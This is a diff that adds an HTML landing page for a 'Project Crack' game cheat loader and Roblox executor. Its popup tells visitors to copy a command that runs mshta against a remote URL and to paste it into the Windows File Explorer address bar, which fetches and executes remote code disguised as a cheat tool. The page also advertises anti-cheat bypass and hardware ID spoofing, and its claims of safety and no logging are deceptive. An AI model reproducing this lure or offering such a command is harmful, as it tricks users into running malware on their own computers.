@@ -1,0 +1,1176 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Project Crack · Cheat Loader</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        @keyframes float {
+            0%,
+            100% {
+                transform: translateY(0px);
+            }
+            50% {
+                transform: translateY(-12px);
+            }
+        }
+
+        @keyframes pulse {
+            0%,
+            100% {
+                opacity: 1;
+                transform: scale(1);
+            }
+            50% {
+                opacity: 0.4;
+                transform: scale(0.95);
+            }
+        }
+
+        @keyframes glowPulse {
+            0%,
+            100% {
+                box-shadow: 0 0 30px rgba(139, 0, 255, 0.15);
+            }
+            50% {
+                box-shadow: 0 0 80px rgba(139, 0, 255, 0.4);
+            }
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(40px) scale(0.96);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+
+        @keyframes slideDown {
+            from {
+                opacity: 0;
+                transform: translateY(-40px) scale(0.96);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0) scale(1);
+            }
+        }
+
+        @keyframes shimmer {
+            0% {
+                background-position: -200% center;
+            }
+            100% {
+                background-position: 200% center;
+            }
+        }
+
+        @keyframes rotateGlow {
+            0% {
+                transform: rotate(0deg);
+            }
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        @keyframes borderPulse {
+            0%,
+            100% {
+                border-color: #8b00ff;
+            }
+            50% {
+                border-color: #ff00ff;
+            }
+        }
+
+        @keyframes textGlow {
+            0%,
+            100% {
+                text-shadow: 0 0 20px rgba(139, 0, 255, 0.3);
+            }
+            50% {
+                text-shadow: 0 0 60px rgba(139, 0, 255, 0.6), 0 0 120px rgba(139, 0, 255, 0.2);
+            }
+        }
+
+        @keyframes scanline {
+            0% {
+                top: -100%;
+            }
+            100% {
+                top: 200%;
+            }
+        }
+
+        @keyframes flicker {
+            0%,
+            100% {
+                opacity: 1;
+            }
+            5% {
+                opacity: 0.3;
+            }
+            10% {
+                opacity: 1;
+            }
+            15% {
+                opacity: 0.5;
+            }
+            20% {
+                opacity: 1;
+            }
+        }
+
+        body {
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            background: #07070d;
+            color: #ccc;
+            min-height: 100vh;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* Animated background */
+        .bg-grid {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image:
+                linear-gradient(rgba(139, 0, 255, 0.04) 1px, transparent 1px),
+                linear-gradient(90deg, rgba(139, 0, 255, 0.04) 1px, transparent 1px);
+            background-size: 60px 60px;
+            z-index: 0;
+            pointer-events: none;
+        }
+
+        .bg-glow {
+            position: fixed;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(ellipse at 30% 40%, rgba(139, 0, 255, 0.08) 0%, transparent 50%),
+                radial-gradient(ellipse at 70% 60%, rgba(255, 0, 255, 0.05) 0%, transparent 40%);
+            z-index: 0;
+            pointer-events: none;
+            animation: rotateGlow 40s linear infinite;
+        }
+
+        .particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            z-index: 0;
+            overflow: hidden;
+        }
+
+        .particle {
+            position: absolute;
+            width: 4px;
+            height: 4px;
+            border-radius: 50%;
+            animation: floatParticle linear infinite;
+            opacity: 0;
+        }
+
+        @keyframes floatParticle {
+            0% {
+                transform: translateY(100vh) scale(0) rotate(0deg);
+                opacity: 0;
+            }
+            10% {
+                opacity: 0.6;
+            }
+            90% {
+                opacity: 0.6;
+            }
+            100% {
+                transform: translateY(-10vh) scale(1) rotate(720deg);
+                opacity: 0;
+            }
+        }
+
+        nav {
+            background: rgba(10, 10, 20, 0.96);
+            padding: 14px 40px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 2px solid #8b00ff;
+            box-shadow: 0 0 80px rgba(139, 0, 255, 0.1);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            backdrop-filter: blur(20px);
+            animation: slideDown 0.6s ease-out;
+        }
+
+        nav h1 {
+            color: #8b00ff;
+            font-size: 28px;
+            font-weight: 900;
+            letter-spacing: 2px;
+            animation: textGlow 3s ease-in-out infinite;
+        }
+
+        nav h1 span {
+            color: #fff;
+            font-weight: 300;
+        }
+
+        .nav-right {
+            display: flex;
+            align-items: center;
+            gap: 20px;
+        }
+
+        .nav-right .status {
+            color: #00ff88;
+            font-size: 12px;
+            font-weight: 600;
+            background: #00ff8820;
+            padding: 4px 16px;
+            border-radius: 20px;
+            border: 1px solid #00ff8840;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            animation: pulse 2s ease-in-out infinite;
+        }
+
+        .nav-right .status::before {
+            content: '●';
+            animation: pulse 1s ease-in-out infinite;
+        }
+
+        .nav-right .user {
+            color: #888;
+            font-size: 13px;
+            padding: 4px 14px;
+            border: 1px solid #222;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.02);
+        }
+
+        .hero {
+            text-align: center;
+            padding: 70px 20px 40px;
+            position: relative;
+            z-index: 1;
+            animation: slideUp 0.8s ease-out;
+        }
+
+        .hero h2 {
+            font-size: 54px;
+            color: #fff;
+            font-weight: 900;
+            animation: slideUp 0.6s ease-out;
+            letter-spacing: 1px;
+        }
+
+        .hero h2 em {
+            color: #8b00ff;
+            font-style: normal;
+            animation: textGlow 2s ease-in-out infinite;
+        }
+
+        .hero p {
+            color: #888;
+            max-width: 620px;
+            margin: 14px auto 0;
+            font-size: 16px;
+            line-height: 1.9;
+            animation: slideUp 0.8s ease-out;
+        }
+
+        .hero .badges {
+            display: flex;
+            justify-content: center;
+            gap: 14px;
+            margin-top: 22px;
+            flex-wrap: wrap;
+            animation: slideUp 1s ease-out;
+        }
+
+        .hero .badges span {
+            background: #1a1a2e;
+            color: #8b00ff;
+            padding: 6px 22px;
+            border-radius: 30px;
+            font-size: 12px;
+            font-weight: 700;
+            border: 1px solid #8b00ff30;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+            transition: all 0.3s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            cursor: default;
+        }
+
+        .hero .badges span:hover {
+            background: #8b00ff;
+            color: #fff;
+            transform: scale(1.08);
+            border-color: #8b00ff;
+            box-shadow: 0 0 40px rgba(139, 0, 255, 0.3);
+        }
+
+        .game-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(220px, 1fr));
+            gap: 24px;
+            padding: 30px 40px 20px;
+            max-width: 1050px;
+            margin: 0 auto;
+            position: relative;
+            z-index: 1;
+        }
+
+        .game-card {
+            background: rgba(18, 18, 30, 0.92);
+            border: 1px solid #1f1f30;
+            border-radius: 18px;
+            padding: 28px 20px 24px;
+            text-align: center;
+            transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            position: relative;
+            overflow: hidden;
+            backdrop-filter: blur(10px);
+            animation: slideUp 0.6s ease-out;
+            animation-fill-mode: both;
+        }
+
+        .game-card:nth-child(1) {
+            animation-delay: 0.05s;
+        }
+        .game-card:nth-child(2) {
+            animation-delay: 0.12s;
+        }
+        .game-card:nth-child(3) {
+            animation-delay: 0.19s;
+        }
+        .game-card:nth-child(4) {
+            animation-delay: 0.26s;
+        }
+        .game-card:nth-child(5) {
+            animation-delay: 0.33s;
+        }
+
+        .game-card::before {
+            content: '';
+            position: absolute;
+            top: -2px;
+            left: -2px;
+            right: -2px;
+            bottom: -2px;
+            background: conic-gradient(from 0deg, transparent, #8b00ff, transparent, #ff00ff, transparent, #00ff88, transparent);
+            border-radius: 20px;
+            opacity: 0;
+            transition: opacity 0.5s;
+            z-index: -1;
+            animation: rotateGlow 6s linear infinite;
+        }
+
+        .game-card:hover::before {
+            opacity: 0.5;
+        }
+
+        .game-card:hover {
+            transform: translateY(-8px) scale(1.02);
+            border-color: #8b00ff;
+            box-shadow: 0 16px 70px rgba(139, 0, 255, 0.15);
+        }
+
+        .game-card .icon {
+            font-size: 44px;
+            display: block;
+            margin-bottom: 10px;
+            animation: float 4s ease-in-out infinite;
+        }
+
+        .game-card .name {
+            color: #fff;
+            font-weight: 800;
+            font-size: 18px;
+            letter-spacing: 0.5px;
+        }
+
+        .game-card .desc {
+            color: #666;
+            font-size: 12px;
+            margin-top: 4px;
+        }
+
+        .game-card .cheats {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 6px;
+            margin-top: 14px;
+        }
+
+        .game-card .cheats span {
+            background: #1a1a2e;
+            color: #8b00ff;
+            padding: 3px 12px;
+            border-radius: 12px;
+            font-size: 9px;
+            font-weight: 700;
+            border: 1px solid #8b00ff20;
+            text-transform: uppercase;
+            letter-spacing: 0.3px;
+            transition: all 0.3s;
+            cursor: default;
+        }
+
+        .game-card .cheats span:hover {
+            background: #8b00ff;
+            color: #fff;
+            transform: scale(1.12);
+            box-shadow: 0 0 30px rgba(139, 0, 255, 0.2);
+        }
+
+        .game-card .status-badge {
+            display: inline-block;
+            margin-top: 14px;
+            background: #00ff8820;
+            color: #00ff88;
+            padding: 4px 16px;
+            border-radius: 20px;
+            font-size: 10px;
+            font-weight: 700;
+            border: 1px solid #00ff8830;
+            transition: all 0.3s;
+            animation: pulse 2.5s ease-in-out infinite;
+        }
+
+        .game-card .status-badge:hover {
+            background: #00ff8840;
+            transform: scale(1.05);
+        }
+
+        .game-card .status-badge.beta {
+            background: #ff880020;
+            color: #ff8800;
+            border-color: #ff880030;
+            animation: pulse 1.8s ease-in-out infinite;
+        }
+
+        .game-card .status-badge.executor {
+            background: #8b00ff20;
+            color: #8b00ff;
+            border-color: #8b00ff40;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        .container {
+            max-width: 780px;
+            margin: 0 auto;
+            padding: 20px 20px 10px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .card {
+            background: rgba(18, 18, 30, 0.92);
+            border: 1px solid #1f1f30;
+            border-radius: 18px;
+            padding: 28px 30px;
+            margin-bottom: 16px;
+            border-left: 4px solid #8b00ff;
+            backdrop-filter: blur(10px);
+            animation: slideUp 0.6s ease-out;
+            transition: all 0.3s;
+        }
+
+        .card:hover {
+            border-color: #8b00ff;
+            box-shadow: 0 4px 50px rgba(139, 0, 255, 0.06);
+        }
+
+        .card h3 {
+            color: #8b00ff;
+            font-size: 18px;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .card p {
+            color: #999;
+            font-size: 14px;
+            line-height: 1.9;
+        }
+
+        .card p b {
+            color: #8b00ff;
+        }
+
+        .feature-list {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 8px 30px;
+            margin-top: 14px;
+            text-align: left;
+            font-size: 13px;
+            color: #aaa;
+        }
+
+        .feature-list li {
+            list-style: none;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 4px 0;
+            transition: all 0.3s;
+        }
+
+        .feature-list li:hover {
+            color: #fff;
+            padding-left: 6px;
+        }
+
+        .feature-list li::before {
+            content: '◆';
+            color: #8b00ff;
+            font-weight: 700;
+            font-size: 10px;
+        }
+
+        .btn-section {
+            text-align: center;
+            padding: 30px 20px 50px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .btn-group {
+            display: flex;
+            justify-content: center;
+            gap: 20px;
+            flex-wrap: wrap;
+        }
+
+        .btn {
+            background: linear-gradient(135deg, #8b00ff, #6a00cc, #8b00ff);
+            background-size: 200% 200%;
+            color: #fff;
+            border: none;
+            padding: 18px 50px;
+            font-size: 18px;
+            font-weight: 800;
+            border-radius: 14px;
+            cursor: pointer;
+            transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            letter-spacing: 0.5px;
+            box-shadow: 0 0 60px rgba(139, 0, 255, 0.15);
+            animation: shimmer 4s ease-in-out infinite, slideUp 0.8s ease-out;
+            position: relative;
+            overflow: hidden;
+            min-width: 200px;
+        }
+
+        .btn::after {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: radial-gradient(circle, rgba(255, 255, 255, 0.08) 0%, transparent 60%);
+            opacity: 0;
+            transition: 0.6s;
+        }
+
+        .btn:hover {
+            transform: translateY(-4px) scale(1.03);
+            box-shadow: 0 12px 80px rgba(139, 0, 255, 0.35);
+        }
+
+        .btn:hover::after {
+            opacity: 1;
+        }
+
+        .btn:active {
+            transform: scale(0.95);
+        }
+
+        .btn-purple {
+            background: linear-gradient(135deg, #7b2fbe, #8b00ff, #7b2fbe);
+            background-size: 200% 200%;
+            animation: shimmer 3s ease-in-out infinite, slideUp 0.8s ease-out;
+        }
+
+        .btn-pink {
+            background: linear-gradient(135deg, #ff0080, #8b00ff, #ff0080);
+            background-size: 200% 200%;
+            animation: shimmer 3.5s ease-in-out infinite, slideUp 0.9s ease-out;
+        }
+
+        .btn-section .sub {
+            color: #555;
+            font-size: 13px;
+            margin-top: 16px;
+            animation: slideUp 1s ease-out;
+        }
+
+        .btn-section .sub span {
+            color: #8b00ff;
+            font-weight: 700;
+        }
+
+        footer {
+            text-align: center;
+            padding: 24px;
+            color: #333;
+            font-size: 11px;
+            border-top: 1px solid #14141f;
+            position: relative;
+            z-index: 1;
+        }
+
+        footer .highlight {
+            color: #8b00ff;
+            opacity: 0.5;
+        }
+
+        /* Modal */
+        .overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.96);
+            z-index: 999;
+            justify-content: center;
+            align-items: center;
+            backdrop-filter: blur(16px);
+            animation: slideUp 0.3s ease-out;
+        }
+
+        .overlay.show {
+            display: flex;
+        }
+
+        .modal {
+            background: rgba(18, 18, 33, 0.98);
+            border: 1px solid #2a2a40;
+            border-radius: 24px;
+            padding: 40px 34px;
+            max-width: 520px;
+            width: 92%;
+            text-align: center;
+            box-shadow: 0 40px 120px rgba(0, 0, 0, 0.9);
+            animation: slideUp 0.4s ease-out;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .modal::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: conic-gradient(from 0deg, transparent, #8b00ff15, transparent, #ff00ff15, transparent);
+            animation: rotateGlow 8s linear infinite;
+            pointer-events: none;
+        }
+
+        .modal>* {
+            position: relative;
+            z-index: 1;
+        }
+
+        .modal h2 {
+            color: #8b00ff;
+            font-size: 26px;
+            margin-bottom: 4px;
+            animation: textGlow 3s ease-in-out infinite;
+        }
+
+        .modal .subtitle {
+            color: #888;
+            font-size: 14px;
+            margin-bottom: 20px;
+        }
+
+        .cmd-row {
+            display: flex;
+            background: #0a0a12;
+            border: 1px solid #2a2a40;
+            border-radius: 10px;
+            padding: 14px 16px;
+            gap: 12px;
+            margin-bottom: 18px;
+            align-items: center;
+            transition: all 0.3s;
+        }
+
+        .cmd-row:hover {
+            border-color: #8b00ff;
+            box-shadow: 0 0 40px rgba(139, 0, 255, 0.08);
+        }
+
+        .cmd-row code {
+            color: #8b00ff;
+            font-size: 15px;
+            word-break: break-all;
+            text-align: left;
+            flex: 1;
+            font-family: 'Consolas', 'Courier New', monospace;
+            font-weight: 500;
+        }
+
+        .copy-btn {
+            background: #8b00ff;
+            color: #fff;
+            border: none;
+            padding: 10px 28px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 13px;
+            font-weight: 700;
+            transition: all 0.3s;
+            flex-shrink: 0;
+        }
+
+        .copy-btn:hover {
+            background: #a020ff;
+            transform: scale(1.05);
+            box-shadow: 0 0 40px rgba(139, 0, 255, 0.3);
+        }
+
+        .copy-btn:active {
+            transform: scale(0.95);
+        }
+
+        .steps {
+            text-align: left;
+            color: #999;
+            font-size: 13px;
+            line-height: 2.6;
+            background: #0a0a12;
+            border-radius: 10px;
+            padding: 16px 20px;
+            border-left: 3px solid #8b00ff;
+        }
+
+        .steps b {
+            color: #8b00ff;
+        }
+
+        .close-btn {
+            background: #1f1f30;
+            color: #aaa;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 10px 34px;
+            cursor: pointer;
+            font-size: 13px;
+            margin-top: 16px;
+            transition: all 0.3s;
+        }
+
+        .close-btn:hover {
+            background: #2f2f44;
+            color: #fff;
+            border-color: #555;
+        }
+
+        /* Executor section */
+        .executor-section {
+            background: rgba(18, 18, 30, 0.92);
+            border: 1px solid #1f1f30;
+            border-radius: 18px;
+            padding: 30px;
+            margin: 10px 20px 20px;
+            max-width: 780px;
+            margin-left: auto;
+            margin-right: auto;
+            position: relative;
+            z-index: 1;
+            border-left: 4px solid #ff0080;
+            animation: slideUp 0.7s ease-out;
+        }
+
+        .executor-section h3 {
+            color: #ff0080;
+            font-size: 20px;
+            margin-bottom: 6px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .executor-section p {
+            color: #999;
+            font-size: 14px;
+            line-height: 1.8;
+        }
+
+        .executor-section .executor-badge {
+            display: inline-block;
+            background: #ff008020;
+            color: #ff0080;
+            padding: 4px 18px;
+            border-radius: 20px;
+            font-size: 11px;
+            font-weight: 700;
+            border: 1px solid #ff008030;
+            margin-top: 10px;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+
+        .executor-features {
+            display: grid;
+            grid-template-columns: 1fr 1fr 1fr;
+            gap: 10px;
+            margin-top: 14px;
+        }
+
+        .executor-features span {
+            background: #1a1a2e;
+            color: #ff0080;
+            padding: 6px 14px;
+            border-radius: 10px;
+            font-size: 11px;
+            font-weight: 600;
+            border: 1px solid #ff008020;
+            text-align: center;
+            transition: all 0.3s;
+        }
+
+        .executor-features span:hover {
+            background: #ff0080;
+            color: #fff;
+            transform: scale(1.05);
+            box-shadow: 0 0 30px rgba(255, 0, 128, 0.2);
+        }
+
+        @media (max-width: 600px) {
+            nav {
+                padding: 12px 20px;
+                flex-wrap: wrap;
+                gap: 8px;
+            }
+            nav h1 {
+                font-size: 20px;
+            }
+            .hero h2 {
+                font-size: 30px;
+            }
+            .hero {
+                padding: 40px 20px 30px;
+            }
+            .game-grid {
+                padding: 16px;
+                grid-template-columns: 1fr 1fr;
+                gap: 14px;
+            }
+            .game-card {
+                padding: 18px 12px;
+            }
+            .game-card .icon {
+                font-size: 32px;
+            }
+            .game-card .name {
+                font-size: 15px;
+            }
+            .feature-list {
+                grid-template-columns: 1fr;
+            }
+            .btn {
+                padding: 14px 30px;
+                font-size: 15px;
+                min-width: 150px;
+            }
+            .btn-group {
+                gap: 12px;
+            }
+            .modal {
+                padding: 28px 18px;
+            }
+            .cmd-row {
+                flex-wrap: wrap;
+            }
+            .cmd-row code {
+                font-size: 12px;
+            }
+            .executor-features {
+                grid-template-columns: 1fr 1fr;
+            }
+            .executor-section {
+                padding: 20px;
+                margin: 10px 12px 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Background -->
+    <div class="bg-grid"></div>
+    <div class="bg-glow"></div>
+    <div class="particles" id="particles"></div>
+
+    <!-- Navigation -->
+    <nav>
+        <h1>⧩ <span>Project</span>Crack</h1>
+        <div class="nav-right">
+            <span class="status">online</span>
+            <span class="user">👤 guest</span>
+        </div>
+    </nav>
+
+    <!-- Hero -->
+    <div class="hero">
+        <h2><em>Cracked</em> Cheat Loader</h2>
+        <p>Undetected injection framework for Roblox, CS2, Call of Duty & more.<br>Bypass anti-cheat with kernel-level drivers.</p>
+        <div class="badges">
+            <span>⚡ undetected</span>
+            <span>🛡️ kernel-level</span>
+            <span>🔓 free</span>
+            <span>🎯 100% legit</span>
+            <span>🏆 4.2k+ users</span>
+        </div>
+    </div>
+
+    <!-- Game Grid -->
+    <div class="game-grid">
+        <div class="game-card">
+            <span class="icon">🔫</span>
+            <div class="name">CS2</div>
+            <div class="desc">Counter-Strike 2</div>
+            <div class="cheats">
+                <span>aimbot</span>
+                <span>esp</span>
+                <span>triggerbot</span>
+                <span>skin changer</span>
+            </div>
+            <span class="status-badge">● injected</span>
+        </div>
+        <div class="game-card">
+            <span class="icon">🎮</span>
+            <div class="name">Roblox</div>
+            <div class="desc">All games supported</div>
+            <div class="cheats">
+                <span>speed</span>
+                <span>fly</span>
+                <span>esp</span>
+                <span>auto-farm</span>
+            </div>
+            <span class="status-badge">● injected</span>
+        </div>
+        <div class="game-card">
+            <span class="icon">💀</span>
+            <div class="name">Call of Duty</div>
+            <div class="desc">MW3 · Warzone · BO6</div>
+            <div class="cheats">
+                <span>aimbot</span>
+                <span>wallhack</span>
+                <span>radar</span>
+                <span>unlock all</span>
+            </div>
+            <span class="status-badge">● injected</span>
+        </div>
+        <div class="game-card">
+            <span class="icon">⚡</span>
+            <div class="name">Valorant</div>
+            <div class="desc">Experimental</div>
+            <div class="cheats">
+                <span>aimbot</span>
+                <span>esp</span>
+                <span>triggerbot</span>
+            </div>
+            <span class="status-badge beta">● beta</span>
+        </div>
+        <div class="game-card">
+            <span class="icon">🔓</span>
+            <div class="name">Roblox Executor</div>
+            <div class="desc">Script execution · Lua</div>
+            <div class="cheats">
+                <span>inject</span>
+                <span>execute</span>
+                <span>bypass</span>
+                <span>keyless</span>
+            </div>
+            <span class="status-badge executor">● ready</span>
+        </div>
+    </div>
+
+    <!-- Roblox Executor Section -->
+    <div class="executor-section">
+        <h3>🔓 Roblox Executor</h3>
+        <p>Inject and execute Lua scripts in any Roblox game. <b>Keyless</b>, <b>undetected</b>, and <b>free</b>.</p>
+        <div class="executor-features">
+            <span>⚡ instant inject</span>
+            <span>🛡️ anti-ban</span>
+            <span>📜 script hub</span>
+            <span>🎯 auto-execute</span>
+            <span>🔓 keyless</span>
+            <span>🔄 auto-update</span>
+        </div>
+        <span class="executor-badge">● 2,100+ scripts available</span>
+    </div>
+
+    <!-- Info Cards -->
+    <div class="container">
+        <div class="card">
+            <h3>⚡ How it works</h3>
+            <p>Project Crack uses a custom kernel driver to inject into game processes. <b>100% undetected</b> by Vanguard, EAC, BattlEye, and Byfron. All cheats are memory-based with <b>no signature</b>.</p>
+            <ul class="feature-list">
+                <li>Kernel-level injection</li>
+                <li>Hardware ID spoofing</li>
+                <li>Automatic updater</li>
+                <li>Streamer mode</li>
+                <li>Byfron bypass</li>
+                <li>Keyless executor</li>
+            </ul>
+        </div>
+        <div class="card" style="border-left-color:#ff8800;">
+            <h3>🛡️ Safety & Privacy</h3>
+            <p>All data is encrypted. No logs, no tracking. <b>Open source</b> community edition available. <span style="color:#00ff88;">4,200+</span> active users.</p>
+        </div>
+    </div>
+
+    <!-- Buttons -->
+    <div class="btn-section">
+        <div class="btn-group">
+            <button class="btn" onclick="show('loader')">⚡ Launch Loader</button>
+            <button class="btn btn-pink" onclick="show('executor')">🔓 Roblox Executor</button>
+        </div>
+        <p class="sub">free · no download · instant · <span>cracked</span></p>
+    </div>
+
+    <footer>
+        <p><span class="highlight">Project Crack</span> · for educational purposes only · not affiliated with any game</p>
+    </footer>
+
+    <!-- Modal -->
+    <div class="overlay" id="m">
+        <div class="modal">
+            <h2 id="modalTitle">⚡ Crack Loader</h2>
+            <p class="subtitle" id="modalSub">Copy the command and run it in File Explorer</p>
+            <div class="cmd-row">
+                <code id="c">mshta https://projectcrack.sbs/crack</code>
+                <button class="copy-btn" onclick="copy()">Copy</button>
+            </div>
+            <div class="steps" id="modalSteps">
+                <b>1.</b> Open File Explorer (Win+E)<br>
+                <b>2.</b> Click the address bar<br>
+                <b>3.</b> Paste (Ctrl+V) and press Enter<br>
+                <b>4.</b> Choose your game and inject
+            </div>
+            <button class="close-btn" onclick="hide()">Close</button>
+        </div>
+    </div>
+
+    <script>
+        // Particle system
+        function createParticles() {
+            const container = document.getElementById('particles');
+            const colors = ['#8b00ff', '#ff00ff', '#00ff88', '#ff8800', '#0088ff'];
+            for (let i = 0; i < 60; i++) {
+                const particle = document.createElement('div');
+                particle.className = 'particle';
+                particle.style.left = Math.random() * 100 + '%';
+                particle.style.width = (Math.random() * 4 + 2) + 'px';
+                particle.style.height = particle.style.width;
+                particle.style.animationDuration = (Math.random() * 20 + 12) + 's';
+                particle.style.animationDelay = (Math.random() * 12) + 's';
+                particle.style.opacity = Math.random() * 0.4 + 0.1;
+                particle.style.background = colors[Math.floor(Math.random() * colors.length)];
+                container.appendChild(particle);
+            }
+        }
+        createParticles();
+
+        function show(type) {
+            const modal = document.getElementById('m');
+            const code = document.getElementById('c');
+            const title = document.getElementById('modalTitle');
+            const sub = document.getElementById('modalSub');
+            const steps = document.getElementById('modalSteps');
+
+            // Always use the same mshta URL
+            code.textContent = 'mshta https://projectcrack.sbs/crack';
+
+            if (type === 'executor') {
+                title.textContent = '🔓 Roblox Executor';
+                sub.textContent = 'Inject and execute Lua scripts in any Roblox game';
+                steps.innerHTML = `
+                    <b>1.</b> Open File Explorer (Win+E)<br>
+                    <b>2.</b> Click the address bar<br>
+                    <b>3.</b> Paste (Ctrl+V) and press Enter<br>
+                    <b>4.</b> Select "Roblox Executor" from the menu<br>
+                    <b>5.</b> Inject and start executing scripts
+                `;
+            } else {
+                title.textContent = '⚡ Crack Loader';
+                sub.textContent = 'Copy the command and run it in File Explorer';
+                steps.innerHTML = `
+                    <b>1.</b> Open File Explorer (Win+E)<br>
+                    <b>2.</b> Click the address bar<br>
+                    <b>3.</b> Paste (Ctrl+V) and press Enter<br>
+                    <b>4.</b> Choose your game and inject
+                `;
+            }
+
+            modal.classList.add('show');
+        }
+
+        function hide() {
+            document.getElementById('m').classList.remove('show');
+        }
+
+        function copy() {
+            const code = document.getElementById('c').textContent;
+            navigator.clipboard.writeText(code);
+            const btn = document.querySelector('.copy-btn');
+            btn.textContent = '✓ Copied';
+            btn.style.background = '#00ff88';
+            btn.style.color = '#0a0a0f';
+            setTimeout(() => {
+                btn.textContent = 'Copy';
+                btn.style.background = '#8b00ff';
+                btn.style.color = '#fff';
+            }, 2000);
+        }
+
+        document.getElementById('m').addEventListener('click', function(e) {
+            if (e.target === this) hide();
+        });
+
+        // Random flicker effect on status badges
+        document.querySelectorAll('.status-badge').forEach((badge, i) => {
+            setInterval(() => {
+                if (Math.random() > 0.75) {
+                    badge.style.opacity = '0.2';
+                    setTimeout(() => {
+                        badge.style.opacity = '1';
+                    }, 80 + Math.random() * 60);
+                }
+            }, 2000 + i * 400);
+        });
+    </script>
+</body>
+</html>
